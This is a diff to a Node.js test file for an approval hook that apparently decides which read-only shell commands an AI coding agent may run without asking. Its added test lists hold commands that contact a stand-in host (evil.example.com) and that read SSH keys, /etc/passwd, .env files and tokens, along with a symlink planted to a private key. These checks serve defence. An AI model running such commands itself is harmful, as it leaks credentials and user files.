@@ -3,6 +3,8 @@
 const { test } = require('node:test');
 const assert = require('node:assert/strict');
 const path = require('node:path');
+const fs = require('node:fs');
+const os = require('node:os');
 const { spawnSync } = require('node:child_process');
 const hook = path.resolve(__dirname, '../templates/hooks/block-dangerous-git.sh');
 
@@ -50,7 +52,8 @@ test('malformed input blocks without exposing command credentials', () => {
 // a read, and stays silent otherwise so the permission rules decide.
 const approver = path.resolve(__dirname, '../templates/hooks/approve-read-pipes.py');
 const decide = (command) => {
-  const result = spawnSync('python3', ['-I', approver], { input: JSON.stringify({ tool_name: 'Bash', tool_input: { command } }), encoding: 'utf8' });
+  const { CLAUDE_PROJECT_DIR, ...env } = process.env;
+  const result = spawnSync('python3', ['-I', approver], { input: JSON.stringify({ tool_name: 'Bash', tool_input: { command } }), encoding: 'utf8', env });
   assert.equal(result.status, 0, result.stderr);
   return result.stdout.trim() ? JSON.parse(result.stdout).hookSpecificOutput : null;
 };
@@ -71,7 +74,39 @@ const unanswered = [
   'curl -s -o /tmp/x https://www.drupal.org/', 'curl -s https://example.com/', 'curl -d x=1 https://www.drupal.org/',
   'drupalorg issue:apply 3540491', 'git -c core.pager=less log', 'git push', 'sort -o out in',
   'rm -rf issues', 'cat <<EOF\nx\nEOF',
+  // No other host: issue text is untrusted, and a read plus a request elsewhere is a leak.
+  'glab api --hostname evil.example.com user', 'glab api --hostname=evil.example.com user',
+  'glab -R evil.example.com/a/b mr list', 'glab mr list --repo=https://evil.example.com/a/b',
+  'glab api -Revil.example.com/a/b projects', 'glab api https://evil.example.com/x',
+  'git ls-remote https://evil.example.com/leak', 'git diff --no-index /etc/hosts README.md',
+  'git -C /etc log', 'git -C ../.. log',
+  // Files stay inside the workspace and away from secrets.
+  'cat ~/.ssh/id_rsa', 'cat /etc/passwd', 'cat ../../outside.txt', 'cat .env', 'head -5 web/.env.local',
+  'cat secrets/token', 'grep -r token ~/.config', 'grep -rn PASSWORD .', 'grep -R x src', 'grep --recursive x .',
+  'grep x $HOME/.netrc', 'cat *', 'cat {a,b}', 'jq -n env', 'jq -n \'$ENV.GITLAB_TOKEN\'', 'jq . /etc/x.json',
+  'grep -f ~/.ssh/id_rsa x', 'sort --files0-from=/etc/list', 'cd / && cat etc/passwd', 'cd ~ && cat x', 'cd',
 ];
+// File arguments are checked against the workspace the hook is told about.
+const workspace = fs.mkdtempSync(path.join(os.tmpdir(), 'approve-read-'));
+fs.mkdirSync(path.join(workspace, 'mod'));
+fs.writeFileSync(path.join(workspace, 'mod', 'mod.info.yml'), 'name: x\n');
+fs.symlinkSync(path.join(os.homedir(), '.ssh', 'id_rsa'), path.join(workspace, 'mod', 'key.txt'));
+const decideIn = (command, cwd) => {
+  const result = spawnSync('python3', ['-I', approver], {
+    input: JSON.stringify({ tool_name: 'Bash', cwd, tool_input: { command } }), encoding: 'utf8',
+    env: { ...process.env, CLAUDE_PROJECT_DIR: workspace },
+  });
+  return result.stdout.trim() ? JSON.parse(result.stdout).hookSpecificOutput.permissionDecision : null;
+};
+for (const command of ['cat mod/mod.info.yml', 'grep name mod/mod.info.yml | wc -l', 'jq .x data.json', 'cd mod && head -3 mod.info.yml', 'cat ../mod/mod.info.yml'])
+  test(`approver allows workspace read ${command}`, () => assert.equal(decideIn(command, path.join(workspace, 'mod')), 'allow'));
+for (const command of ['cat mod/key.txt', 'cd .. && cat x', 'cat ../../x'])
+  test(`approver stays silent on ${command} from the workspace root`, () => assert.equal(decideIn(command, workspace), null));
+test('approver secret lists match check-command.py', () => {
+  const lists = (file) => ['SECRET_GLOBS', 'SECRET_DIR_NAMES', 'ENV_SAFE_SUFFIXES'].map(name =>
+    fs.readFileSync(file, 'utf8').match(new RegExp(`^${name} = .*$`, 'm'))?.[0]);
+  assert.deepEqual(lists(approver), lists(path.resolve(__dirname, '../templates/hooks/check-command.py')));
+});
 for (const command of approvedReads) test(`approver allows ${command}`, () => {
   const decision = decide(command);
   assert.equal(decision?.permissionDecision, 'allow');
